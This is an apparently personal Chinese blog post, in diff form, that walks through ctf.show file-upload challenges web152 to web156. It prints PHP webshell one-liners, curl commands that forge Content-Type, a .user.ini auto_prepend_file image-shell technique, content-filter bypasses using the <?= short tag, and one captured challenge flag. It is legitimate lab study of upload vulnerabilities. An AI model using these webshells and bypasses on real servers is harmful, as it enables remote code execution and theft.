@@ -1,0 +1,925 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+<meta name="viewport"
+      content="width=device-width, initial-scale=1.0, maximum-scale=1.0, minimum-scale=1.0">
+<meta http-equiv="X-UA-Compatible" content="ie=edge">
+
+    <meta name="author" content="John Doe">
+
+
+
+
+
+<title>文件上传从入门到入坟 | 菜菜のblog</title>
+
+
+
+    <link rel="icon" href="/favicon.ico">
+
+
+
+
+    <!-- stylesheets list from _config.yml -->
+    
+    <link rel="stylesheet" href="/css/style.css">
+    
+
+
+
+    <!-- scripts list from _config.yml -->
+    
+    <script src="/js/script.js"></script>
+    
+    <script src="/js/tocbot.min.js"></script>
+    
+
+
+
+    
+    
+        
+    
+
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+
+<body>
+    <script>
+        // this function is used to check current theme before page loaded.
+        (() => {
+            const pagebody = document.getElementsByTagName('body')[0]
+
+            function setTheme(status) {
+
+                if (status === 'dark') {
+                    window.sessionStorage.theme = 'dark'
+                    pagebody.classList.add('dark-theme');
+
+                } else if (status === 'light') {
+                    window.sessionStorage.theme = 'light'
+                    pagebody.classList.remove('dark-theme');
+                }
+            };
+
+            setTheme(window.sessionStorage.theme)
+        })();
+    </script>
+
+    <div class="wrapper">
+        <header>
+    <nav class="navbar">
+        <div class="container">
+            <div class="navbar-header header-logo"><a href="/">saisi&#39;s Blog</a></div>
+            <div class="menu navbar-right">
+                
+                <a class="menu-item" href="/archives">Posts</a>
+                
+                <a class="menu-item" href="/category">Categories</a>
+                
+                <a class="menu-item" href="/tag">Tags</a>
+                
+                <a class="menu-item" href="/about">About</a>
+                
+                
+                <input id="switch_default" type="checkbox" class="switch_default">
+                <label for="switch_default" class="toggleBtn"></label>
+            </div>
+        </div>
+    </nav>
+
+    
+    <nav class="navbar-mobile" id="nav-mobile">
+        <div class="container">
+            <div class="navbar-header">
+                <div>
+                    <a href="/">saisi&#39;s Blog</a><a id="mobile-toggle-theme">·&nbsp;Light</a>
+                </div>
+                <div class="menu-toggle" onclick="mobileBtn()">
+                    <svg class="menu-icon" xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><path fill="currentColor" d="M4.5 17.27q-.213 0-.356-.145T4 16.768t.144-.356t.356-.143h15q.213 0 .356.144q.144.144.144.357t-.144.356t-.356.143zm0-4.77q-.213 0-.356-.144T4 11.999t.144-.356t.356-.143h15q.213 0 .356.144t.144.357t-.144.356t-.356.143zm0-4.77q-.213 0-.356-.143Q4 7.443 4 7.23t.144-.356t.356-.143h15q.213 0 .356.144T20 7.23t-.144.356t-.356.144z"/></svg>
+                    <svg class="close-icon" xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><!-- Icon from Material Symbols Light by Google - https://github.com/google/material-design-icons/blob/master/LICENSE --><path fill="currentColor" d="m12 12.708l-5.246 5.246q-.14.14-.344.15t-.364-.15t-.16-.354t.16-.354L11.292 12L6.046 6.754q-.14-.14-.15-.344t.15-.364t.354-.16t.354.16L12 11.292l5.246-5.246q.14-.14.345-.15q.203-.01.363.15t.16.354t-.16.354L12.708 12l5.246 5.246q.14.14.15.345q.01.203-.15.363t-.354.16t-.354-.16z"/></svg>
+                </div>
+            </div>
+            <div class="menu" id="mobile-menu">
+                
+                <a class="menu-item" href="/archives">Posts</a>
+                
+                <a class="menu-item" href="/category">Categories</a>
+                
+                <a class="menu-item" href="/tag">Tags</a>
+                
+                <a class="menu-item" href="/about">About</a>
+                
+            </div>
+        </div>
+    </nav>
+
+</header>
+<script>
+    var mobileBtn = function f() {
+        var toggleMenu = document.getElementsByClassName("menu-toggle")[0];
+        var mobileMenu = document.getElementById("mobile-menu");
+        if (toggleMenu.classList.contains("active")) {
+            toggleMenu.classList.remove("active")
+            mobileMenu.classList.remove("active")
+        } else {
+            toggleMenu.classList.add("active")
+            mobileMenu.classList.add("active")
+        }
+    }
+</script>
+            <div class="main">
+                <div class="container">
+    
+    
+        <div class="post-toc">
+    <div class="tocbot-list">
+    </div>
+    <div class="tocbot-list-menu">
+        <a class="tocbot-toc-expand" onclick="expand_toc()">Expand all</a>
+        <a onclick="go_top()">Back to top</a>
+        <a onclick="go_bottom()">Go to bottom</a>
+    </div>
+</div>
+
+<script>
+    var tocbot_timer;
+    var DEPTH_MAX = 6; // 为 6 时展开所有
+    var tocbot_default_config = {
+        tocSelector: '.tocbot-list',
+        contentSelector: '.post-content',
+        headingSelector: 'h1, h2, h3, h4, h5',
+        orderedList: false,
+        scrollSmooth: true,
+        onClick: extend_click,
+    };
+
+    function extend_click() {
+        clearTimeout(tocbot_timer);
+        tocbot_timer = setTimeout(function() {
+            tocbot.refresh(obj_merge(tocbot_default_config, {
+                hasInnerContainers: true
+            }));
+        }, 420); // 这个值是由 tocbot 源码里定义的 scrollSmoothDuration 得来的
+    }
+
+    document.ready(function() {
+        tocbot.init(obj_merge(tocbot_default_config, {
+            collapseDepth: 1
+        }));
+    });
+
+    function expand_toc() {
+        var b = document.querySelector('.tocbot-toc-expand');
+        var expanded = b.getAttribute('data-expanded');
+        expanded ? b.removeAttribute('data-expanded') : b.setAttribute('data-expanded', true);
+        tocbot.refresh(obj_merge(tocbot_default_config, {
+            collapseDepth: expanded ? 1 : DEPTH_MAX
+        }));
+        b.innerText = expanded ? 'Expand all' : 'Collapse all';
+    }
+
+    function go_top() {
+        window.scrollTo(0, 0);
+    }
+
+    function go_bottom() {
+        window.scrollTo(0, document.body.scrollHeight);
+    }
+
+    function obj_merge(target, source) {
+        for (var item in source) {
+            if (source.hasOwnProperty(item)) {
+                target[item] = source[item];
+            }
+        }
+        return target;
+    }
+</script>
+    
+
+    
+    <article class="post-wrap">
+        <header class="post-header">
+            <h1 class="post-title">文件上传从入门到入坟</h1>
+            
+                <div class="post-meta">
+                    
+                        Author: <a itemprop="author" rel="author" href="/">John Doe</a>
+                    
+
+                    
+                        <span class="post-time">
+                        Date: <a href="#">November 26, 2026&nbsp;&nbsp;10:00:00</a>
+                        </span>
+                    
+                    
+                        <span class="post-category">
+                    Category:
+                            
+                                <a href="/categories/Web%E5%AE%89%E5%85%A8/">Web安全</a>
+                            
+                        </span>
+                    
+                </div>
+            
+        </header>
+
+        <div class="post-content">
+            <h1 id="文件上传从入门到入坟"><a href="#文件上传从入门到入坟" class="headerlink" title="文件上传从入门到入坟"></a>文件上传从入门到入坟</h1><blockquote>
+<p>学习路线（逐个推进，学完一节更新一节）：<br>①概念与全景图 → ②前端JS绕过 → ③MIME绕过 → ④黑名单花式绕过（大小写&#x2F;双写&#x2F;特殊后缀&#x2F;末尾字符） → ⑤.htaccess与.user.ini → ⑥图片马与内容检测 → ⑦%00截断 → ⑧条件竞争 → ⑨中间件解析漏洞 → ⑩二次渲染 → 实战：upload-labs &#x2F; ctf.show web151+</p>
+</blockquote>
+<hr>
+<h1 id="一、什么是文件上传漏洞"><a href="#一、什么是文件上传漏洞" class="headerlink" title="一、什么是文件上传漏洞"></a>一、什么是文件上传漏洞</h1><h2 id="概念"><a href="#概念" class="headerlink" title="概念"></a>概念</h2><p>文件上传本身是<strong>正常功能</strong>（头像、附件、图片床）。漏洞出现在：服务器对上传的文件<strong>验证不严或验证可被绕过</strong>，攻击者得以上传一个可执行的脚本文件（WebShell），且该文件被存放在 Web 可访问、会被解析执行的目录下——之后访问它，代码就在服务器上跑起来了。</p>
+<p>典型场景：上传头像处，预期是图片，实际传了 PHP 一句话木马，然后访问 <code>/upload/shell.php?a=whoami</code> 直接命令执行。</p>
+<h2 id="一句话本质"><a href="#一句话本质" class="headerlink" title="一句话本质"></a>一句话本质</h2><p><strong>文件内容可控 + 文件路径可预测 + 路径会被服务器解析执行 &#x3D; RCE</strong></p>
+<p>三要素缺一，攻击就不成立：</p>
+<table>
+<thead>
+<tr>
+<th>缺哪个</th>
+<th>效果</th>
+<th>对应的防御思路</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>内容不可控</td>
+<td>木马代码被销毁&#x2F;改写</td>
+<td>图片二次渲染、重写图片</td>
+</tr>
+<tr>
+<td>路径不可预测</td>
+<td>传上去了也找不到</td>
+<td>随机重命名（md5+时间戳）</td>
+</tr>
+<tr>
+<td>不会被解析</td>
+<td>找到了也只是一张图</td>
+<td>存到不解析脚本的目录&#x2F;OSS、禁止执行权限</td>
+</tr>
+</tbody></table>
+<p>反过来看，<strong>所有上传绕过技巧都是在凑齐这三要素</strong>——这是整个知识体系的主线。</p>
+<h2 id="WebShell-与连接工具"><a href="#WebShell-与连接工具" class="headerlink" title="WebShell 与连接工具"></a>WebShell 与连接工具</h2><p>一句话木马家族（后面所有实战都是想办法把它传上去）：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span> @<span class="keyword">eval</span>(<span class="variable">$_POST</span>[<span class="string">&#x27;cmd&#x27;</span>]); <span class="meta">?&gt;</span>      <span class="comment">// 经典 POST 马</span></span><br><span class="line"><span class="meta">&lt;?php</span> @<span class="keyword">eval</span>(<span class="variable">$_GET</span>[<span class="string">&#x27;cmd&#x27;</span>]); <span class="meta">?&gt;</span>       <span class="comment">// GET 马，方便测试</span></span><br><span class="line"><span class="meta">&lt;?php</span> <span class="title function_ invoke__">system</span>(<span class="variable">$_GET</span>[<span class="string">&#x27;a&#x27;</span>]); <span class="meta">?&gt;</span>        <span class="comment">// 命令执行马</span></span><br><span class="line"><span class="meta">&lt;?=</span> `<span class="variable">$_GET</span>[a]`; <span class="meta">?&gt;</span>                  <span class="comment">// 短标签+反引号（万能壳，php特性篇讲过）</span></span><br></pre></td></tr></table></figure>
+
+<p>连接工具：<strong>蚁剑</strong>（明文）、<strong>冰蝎</strong>（AES加密流量）、<strong>哥斯拉</strong>（加密+免杀）、菜刀（远古）。CTF 里简单题直接浏览器&#x2F;蚁剑即可。</p>
+<hr>
+<h1 id="二、一次上传的完整流程（过滤点都在哪）"><a href="#二、一次上传的完整流程（过滤点都在哪）" class="headerlink" title="二、一次上传的完整流程（过滤点都在哪）"></a>二、一次上传的完整流程（过滤点都在哪）</h1><p>理解流程，才知道在哪一层动手：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br></pre></td><td class="code"><pre><span class="line">浏览器选择文件</span><br><span class="line">   │</span><br><span class="line">   ├─① 前端 JS 检查（onchange 时查后缀）        ← 拦君子不拦黑客</span><br><span class="line">   │</span><br><span class="line">构造 HTTP 请求 ──② Content-Type / filename 可改  ← Burp 改包</span><br><span class="line">   │</span><br><span class="line">后端接收 $_FILES</span><br><span class="line">   │</span><br><span class="line">   ├─③ MIME 类型检查（$_FILES[&#x27;f&#x27;][&#x27;type&#x27;]）     ← 来自请求头，可伪造</span><br><span class="line">   ├─④ 后缀名检查（黑名单 or 白名单）            ← 主战场，套路最多</span><br><span class="line">   ├─⑤ 文件内容检查（getimagesize / 文件头）     ← 图片马应对</span><br><span class="line">   │</span><br><span class="line">move_uploaded_file() 移动落盘</span><br><span class="line">   │</span><br><span class="line">   ├─⑥ 重命名/随机化                            ← 条件竞争应对</span><br><span class="line">   │</span><br><span class="line">用户访问 URL</span><br><span class="line">   │</span><br><span class="line">   └─⑦ 中间件（Apache/Nginx/IIS）解析           ← 解析漏洞在此发生</span><br></pre></td></tr></table></figure>
+
+<p>关键认知：<strong>①②③都发生在客户端可控的数据上，天然不可信</strong>；真正有效的防御只能在服务端（④⑤⑥⑦）做。所以 CTF 题的前半段几乎都是”如何骗过后端的第④⑤步”。</p>
+<p><code>$_FILES</code> 数组里各字段的来源（谁可控一目了然）：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$_FILES</span>[<span class="string">&#x27;file&#x27;</span>][<span class="string">&#x27;name&#x27;</span>]      <span class="comment">// 文件名 ← 请求里 filename= 字段，完全可控</span></span><br><span class="line"><span class="variable">$_FILES</span>[<span class="string">&#x27;file&#x27;</span>][<span class="string">&#x27;type&#x27;</span>]      <span class="comment">// MIME ← 请求里 Content-Type 头，完全可控</span></span><br><span class="line"><span class="variable">$_FILES</span>[<span class="string">&#x27;file&#x27;</span>][<span class="string">&#x27;tmp_name&#x27;</span>]  <span class="comment">// 临时文件路径 ← 服务器生成，不可控</span></span><br><span class="line"><span class="variable">$_FILES</span>[<span class="string">&#x27;file&#x27;</span>][<span class="string">&#x27;size&#x27;</span>]      <span class="comment">// 大小</span></span><br><span class="line"><span class="variable">$_FILES</span>[<span class="string">&#x27;file&#x27;</span>][<span class="string">&#x27;error&#x27;</span>]     <span class="comment">// 错误码</span></span><br></pre></td></tr></table></figure>
+
+<hr>
+<h1 id="三、实战记录"><a href="#三、实战记录" class="headerlink" title="三、实战记录"></a>三、实战记录</h1><h2 id="web152：MIME-类型验证（2026-11-26）"><a href="#web152：MIME-类型验证（2026-11-26）" class="headerlink" title="web152：MIME 类型验证（2026-11-26）"></a>web152：MIME 类型验证（2026-11-26）</h2><p><strong>题目</strong>：ctf.show WEB入门 文件上传 web152<br><strong>页面特征</strong>：layui 上传按钮 <code>exts:&#39;png&#39;</code>（前端限制只能选 png），页面提示「后端校验要严密」</p>
+<h3 id="探测过程"><a href="#探测过程" class="headerlink" title="探测过程"></a>探测过程</h3><ol>
+<li>直接传 <code>.php</code>：<code>curl -F &quot;file=@shell.php&quot; .../upload.php</code> → <code>{&quot;code&quot;:2,&quot;msg&quot;:&quot;文件类型不合规&quot;}</code><br>→ 后端有 MIME 校验（第③层），注意报错只说”类型”，<strong>没说后缀</strong></li>
+<li>伪造 MIME 再传 → <code>{&quot;code&quot;:0,&quot;msg&quot;:&quot;upload/shell.php&quot;}</code><br>→ 后缀原样落盘，说明后端<strong>根本不查后缀</strong></li>
+</ol>
+<h3 id="payload"><a href="#payload" class="headerlink" title="payload"></a>payload</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 马（shell.php）: &lt;?php system($_GET[&quot;a&quot;]); ?&gt;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 上传：-F 里 ;type= 伪造该 part 的 Content-Type</span></span><br><span class="line">curl -F <span class="string">&quot;file=@shell.php;type=image/png&quot;</span> https://xxx/upload.php</span><br><span class="line"></span><br><span class="line"><span class="comment"># 执行命令：马在 upload/shell.php，命令走 GET 参数 a</span></span><br><span class="line">curl <span class="string">&quot;https://xxx/upload/shell.php?a=ls%20/var/www/html&quot;</span></span><br><span class="line">curl <span class="string">&quot;https://xxx/upload/shell.php?a=cat%20/var/www/html/flag.php&quot;</span></span><br></pre></td></tr></table></figure>
+
+<p>Burp 等价改法：multipart part 里的 <code>Content-Type: application/octet-stream</code> 改成 <code>image/png</code>，其余不动。</p>
+<h3 id="原理"><a href="#原理" class="headerlink" title="原理"></a>原理</h3><ul>
+<li>后端校验的是 <code>$_FILES[&#39;file&#39;][&#39;type&#39;]</code>，值来自 HTTP 请求中该 part 的 Content-Type 头——<strong>客户端自报家门</strong>，等于问攻击者”你是图片吗”，攻击者说是就是</li>
+<li>只查 MIME、不查后缀 → RCE 三要素全部凑齐：内容可控（马原样落盘）+ 路径可预测（<code>upload/原文件名</code>）+ 会被解析（upload 目录正常执行 PHP）</li>
+<li>前端 layui <code>exts:&#39;png&#39;</code> 只拦浏览器的文件选择框；用 curl 完全绕开浏览器，第①层防御形同虚设</li>
+</ul>
+<h3 id="经验沉淀"><a href="#经验沉淀" class="headerlink" title="经验沉淀"></a>经验沉淀</h3><ul>
+<li>上传报错「文件类型不合规」→ 第一反应改 part 的 Content-Type</li>
+<li>ctf.show flag 惯例位置：<code>/var/www/html/flag.php</code>，值在 PHP 变量 <code>$flag</code> 里——浏览器直接访问是空白页，必须 cat 读源码</li>
+<li>传”万能壳”（命令从 GET 参数读）比传死命令的马好：传一次，之后任意命令都不用重传</li>
+</ul>
+<h3 id="手动复现：Burp-抓包改包（浏览器流）"><a href="#手动复现：Burp-抓包改包（浏览器流）" class="headerlink" title="手动复现：Burp 抓包改包（浏览器流）"></a>手动复现：Burp 抓包改包（浏览器流）</h3><p>本地把马存成 <code>shell.png</code> 骗过 layui 前端选择框 → 上传时 BP 拦截 → 改两处 → 放行：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">Content-Disposition: form-data; name=&quot;file&quot;; filename=&quot;hack.php&quot;   ← ①后缀改成 .php</span><br><span class="line">Content-Type: image/png                                            ← ②MIME 谎报图片</span><br><span class="line"></span><br><span class="line">&lt;?php system($_GET[&quot;a&quot;]); ?&gt;</span><br></pre></td></tr></table></figure>
+
+<p>一个请求说两个谎，而 <code>$_FILES</code> 的 name&#x2F;type 恰恰读的就是这两个客户端自报字段。与 curl 的 <code>;type=image/png</code> 本质相同，BP 流的好处是全程在浏览器里操作，适合前端限制复杂、不方便构造 multipart 的场合。</p>
+<h2 id="web153：文件名黑名单-user-ini-曲线救国（2026-11-26）"><a href="#web153：文件名黑名单-user-ini-曲线救国（2026-11-26）" class="headerlink" title="web153：文件名黑名单 + .user.ini 曲线救国（2026-11-26）"></a>web153：文件名黑名单 + .user.ini 曲线救国（2026-11-26）</h2><p><strong>题目</strong>：ctf.show WEB入门 文件上传 web153<br><strong>页面特征</strong>：与 web152 完全相同（layui <code>exts:&#39;png&#39;</code> + 提示「后端校验要严密」）——差异全在 upload.php 后端逻辑里，必须靠探针试探</p>
+<h3 id="探针过程（报错即情报）"><a href="#探针过程（报错即情报）" class="headerlink" title="探针过程（报错即情报）"></a>探针过程（报错即情报）</h3><table>
+<thead>
+<tr>
+<th>探针</th>
+<th>返回</th>
+<th>推断</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>shell.php 裸传</td>
+<td>❌ 文件类型不合规</td>
+<td></td>
+</tr>
+<tr>
+<td>shell.php + <code>;type=image/png</code></td>
+<td>❌ <strong>仍被拒</strong></td>
+<td>与152的本质区别：后端查<strong>文件名</strong>，骗MIME失效</td>
+</tr>
+<tr>
+<td>.user.ini + 伪装MIME</td>
+<td>✅ <code>upload/.user.ini</code></td>
+<td>黑名单漏网：文件名不含”php”即放行</td>
+</tr>
+<tr>
+<td>1.png（GIF89a+马）</td>
+<td>✅ <code>upload/1.png</code></td>
+<td>图片天然放行</td>
+</tr>
+</tbody></table>
+<p>→ 防御画像：<code>preg_match(&#39;/php/i&#39;, $filename)</code> 式黑名单，只想到拦脚本后缀，没想到<strong>配置文件</strong>。</p>
+<h3 id="payload-1"><a href="#payload-1" class="headerlink" title="payload"></a>payload</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># .user.ini      内容: auto_prepend_file=1.png</span></span><br><span class="line"><span class="comment"># 1.png          内容: GIF89a（换行）&lt;?php system($_GET[&quot;a&quot;]); ?&gt;</span></span><br><span class="line"></span><br><span class="line">curl -F <span class="string">&quot;file=@.user.ini;type=image/png&quot;</span> https://xxx/upload.php</span><br><span class="line">curl -F <span class="string">&quot;file=@1.png;type=image/png&quot;</span>     https://xxx/upload.php</span><br><span class="line"></span><br><span class="line"><span class="comment"># 点火：访问题目放在 upload 目录里的空壳 index.php</span></span><br><span class="line">curl <span class="string">&quot;https://xxx/upload/index.php?a=cat /var/www/html/flag.php&quot;</span></span><br></pre></td></tr></table></figure>
+
+<p>成功输出的特征签名（证明 prepend 生效）：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">GIF89a          ← 1.png 里 PHP 标签外的文本被原样输出</span><br><span class="line">&lt;命令结果&gt;       ← 马执行了</span><br><span class="line">nothing here    ← index.php 自己的内容（出题人留的点火点）</span><br></pre></td></tr></table></figure>
+
+<h3 id="背景知识"><a href="#背景知识" class="headerlink" title="背景知识"></a>背景知识</h3><p>INI &#x2F; .user.ini 的完整机制见文末「四、背景知识专题：从一张便签到立法权」。</p>
+<h3 id="原理-1"><a href="#原理-1" class="headerlink" title="原理"></a>原理</h3><ul>
+<li>PHP 以 <strong>CGI&#x2F;FastCGI（php-fpm）模式</strong>运行时，执行某目录下任何 PHP 脚本前，会先读该目录的 <code>.user.ini</code> 当局部配置；<code>auto_prepend_file=1.png</code> 让 1.png 在<strong>每个脚本执行前被 include</strong></li>
+<li>我们没传任何 .php 木马，但木马跑起来了——<code>.user.ini</code> 不是 shell，是让别的文件变成 shell 的<strong>配置单</strong></li>
+<li>黑名单思维的通病：<strong>名单永远列不全</strong>。出题人拦了 php，忘了”配置也能杀人”</li>
+</ul>
+<h3 id="经验沉淀-1"><a href="#经验沉淀-1" class="headerlink" title="经验沉淀"></a>经验沉淀</h3><ul>
+<li>上传目录里<strong>已存在 PHP 文件</strong>（哪怕内容为空）+ 后缀黑名单 → <code>.user.ini</code> 几乎是标准答案</li>
+<li>GIF89a 的作用本题没体现（后端不查内容），它是给 getimagesize&#x2F;文件头检测准备的——输出时多一行 <code>GIF89a</code> 无害</li>
+<li><code>.user.ini</code> 有 300 秒缓存（<code>user_ini.cache_ttl</code>），但坑只出现在<strong>修改</strong>已生效的 .user.ini 之后；容器里首次上传立即生效（本题实测）</li>
+</ul>
+<h2 id="web154：内容黑名单"><a href="#web154：内容黑名单" class="headerlink" title="web154：内容黑名单 + &lt;?= 短标签（2026-11-27）"></a>web154：内容黑名单 + <code>&lt;?=</code> 短标签（2026-11-27）</h2><p><strong>题目</strong>：ctf.show WEB入门 文件上传 web154<br><strong>页面特征</strong>：与 152&#x2F;153 完全相同，差异全在后端</p>
+<h3 id="差量探针（每发只带一个脏变量，隔离防线）"><a href="#差量探针（每发只带一个脏变量，隔离防线）" class="headerlink" title="差量探针（每发只带一个脏变量，隔离防线）"></a>差量探针（每发只带一个脏变量，隔离防线）</h3><table>
+<thead>
+<tr>
+<th>探针</th>
+<th>文件名</th>
+<th>内容</th>
+<th>返回</th>
+<th>结论</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>A <code>probe_clean.php</code></td>
+<td>含php ❌</td>
+<td><code>hello world</code> ✅</td>
+<td><code>code:2</code> 文件<strong>类型</strong>不合规</td>
+<td>文件名黑名单继承153</td>
+</tr>
+<tr>
+<td>B <code>probe_dirty.png</code></td>
+<td>✅</td>
+<td>含 <code>&lt;?php</code> ❌</td>
+<td><code>code:3</code> 文件<strong>内容</strong>不合规</td>
+<td><strong>新增内容检查</strong>，连错误码都单独编了</td>
+</tr>
+<tr>
+<td>C <code>.user.ini</code></td>
+<td>✅</td>
+<td><code>auto_prepend_file=1.png</code> ✅</td>
+<td>✅ 落盘</td>
+<td>内容无 “php” 字样</td>
+</tr>
+<tr>
+<td>D <code>1.png</code></td>
+<td>✅</td>
+<td><code>&lt;?=system($_GET[&#39;a&#39;]);</code> ✅</td>
+<td>✅ 落盘</td>
+<td>短标签天然不含 “php”</td>
+</tr>
+</tbody></table>
+<p>→ 防御画像：文件名、内容两道黑名单，拦的都是 <code>php</code> 字样（<code>preg_match(&#39;/php/i&#39;)</code> 式）。</p>
+<h3 id="payload-2"><a href="#payload-2" class="headerlink" title="payload"></a>payload</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># .user.ini: auto_prepend_file=1.png</span></span><br><span class="line"><span class="comment"># 1.png:     GIF89a（换行）&lt;?=system($_GET[&#x27;a&#x27;]);     ← 全文无 &quot;php&quot; 三字母</span></span><br><span class="line"></span><br><span class="line">curl -F <span class="string">&quot;file=@.user.ini;type=image/png&quot;</span> https://xxx/upload.php</span><br><span class="line">curl -F <span class="string">&quot;file=@1.png;type=image/png&quot;</span>     https://xxx/upload.php</span><br><span class="line"><span class="comment"># 点火，命令走 GET 现场传</span></span><br><span class="line">curl <span class="string">&quot;https://xxx/upload/index.php?a=cat /var/www/html/flag.php&quot;</span></span><br></pre></td></tr></table></figure>
+
+<h3 id="原理-2"><a href="#原理-2" class="headerlink" title="原理"></a>原理</h3><ol>
+<li><strong><code>&lt;?=</code> 短标签</strong>（PHP 5.4+ 永远可用）天然不含 “php” 字样 → 穿内容黑名单；<code>&lt;?</code> 裸短标签依赖 <code>short_open_tag=On</code>（默认 Off），不可靠，<code>&lt;?=</code> 才是标准答案</li>
+<li><strong>过滤只发生在上传时，不发生在运行时</strong>：<code>cat /var/www/html/flag.php</code> 命令本身含 “php”，绝不能写死在 1.png 里（上传即被拦），必须走 GET 参数现场传入——万能壳 &gt; 死马的又一实证</li>
+<li>输出细节：flag 打印两遍 &#x3D; <code>system()</code> 自己输出全部结果 + 其返回值（最后一行）又被 <code>&lt;?=</code> echo 一次</li>
+</ol>
+<h3 id="flag"><a href="#flag" class="headerlink" title="flag"></a>flag</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ctfshow&#123;e7b8c05b-0ac9-41a9-8133-61666ad7b1fc&#125;</span><br></pre></td></tr></table></figure>
+
+<h3 id="经验沉淀-2"><a href="#经验沉淀-2" class="headerlink" title="经验沉淀"></a>经验沉淀</h3><ul>
+<li><strong>错误码&#x2F;文案是情报地图</strong>：<code>code:2 类型</code> vs <code>code:3 内容</code>，两道防线自己在报错里报了户口</li>
+<li><strong>差量探针法</strong>：每发探针只带一个脏变量（名脏内容净 &#x2F; 名净内容脏），谁被拒就是谁的问题——黑盒过滤逻辑的标准测绘手段</li>
+<li>内容拦 “php” 字样时的干净写法就认准 <code>&lt;?=</code>；<code>&lt;script language=&quot;php&quot;&gt;</code> 之类反而自带 “php” 会被拦</li>
+</ul>
+<h2 id="web155：本人自学拿下（2026-11-29）"><a href="#web155：本人自学拿下（2026-11-29）" class="headerlink" title="web155：本人自学拿下（2026-11-29）"></a>web155：本人自学拿下（2026-11-29）</h2><p>防御与 web154 相差不大，沿用老打法直接过：<code>.user.ini</code>（<code>auto_prepend_file=1.png</code>）+ <code>GIF89a</code> + <code>&lt;?=</code> 系图片马，点火 <code>/upload/index.php</code>。——独立完成，方法迁移成功 ✓</p>
+<h2 id="web156：组合拦截-死马通配符绕过（2026-11-29）"><a href="#web156：组合拦截-死马通配符绕过（2026-11-29）" class="headerlink" title="web156：组合拦截 + 死马通配符绕过（2026-11-29）"></a>web156：组合拦截 + 死马通配符绕过（2026-11-29）</h2><p><strong>题目</strong>：ctf.show WEB入门 文件上传 web156</p>
+<h3 id="探针过程（四轮二分式-pinpoint）"><a href="#探针过程（四轮二分式-pinpoint）" class="headerlink" title="探针过程（四轮二分式 pinpoint）"></a>探针过程（四轮二分式 pinpoint）</h3><p><strong>第1轮（基础差量）</strong>：</p>
+<table>
+<thead>
+<tr>
+<th>探针</th>
+<th>结果</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>&lt;?=system($_GET[&#39;a&#39;]);</code>（154原答案）</td>
+<td>❌ 报code:2”类型”——<strong>错误文案复用了，在撒谎</strong></td>
+</tr>
+<tr>
+<td><code>&lt;?PHP</code> 大写变体</td>
+<td>❌</td>
+</tr>
+<tr>
+<td><code>.user.ini</code></td>
+<td>✅ 落盘</td>
+</tr>
+<tr>
+<td>纯净内容</td>
+<td>✅</td>
+</tr>
+</tbody></table>
+<p><strong>第2轮（钉 php 过滤）</strong>：纯 <code>&lt;?</code> ✅、<code>&lt;?abc</code> ✅、小写 <code>php</code> 字符串 ❌、大写 <code>PHP</code> 字符串 ❌<br>→ 内容过滤升级：<strong>大小写不敏感拦 “php”</strong>（154→156 的显性升级点）</p>
+<p><strong>第3轮（分离触发词）</strong>：<code>system</code> ✅、<code>&lt;?=</code> ✅、<code>$_GET</code> ✅ —— 三个嫌疑词<strong>单独出现全部无辜</strong></p>
+<p><strong>第4轮（组合定位）</strong>：<code>&lt;?=system(&#39;a&#39;);</code> ✅（引号也无辜！）、<code>&lt;?=system($_GET[1]);</code> ❌、<code>$_REQUEST</code> 变体 ❌<br>→ 凶手锁定：<strong><code>system($_</code> 组合</strong>——出题人拦的不是词，是”从超全局变量取参喂给 system”这个一句话马模式本身</p>
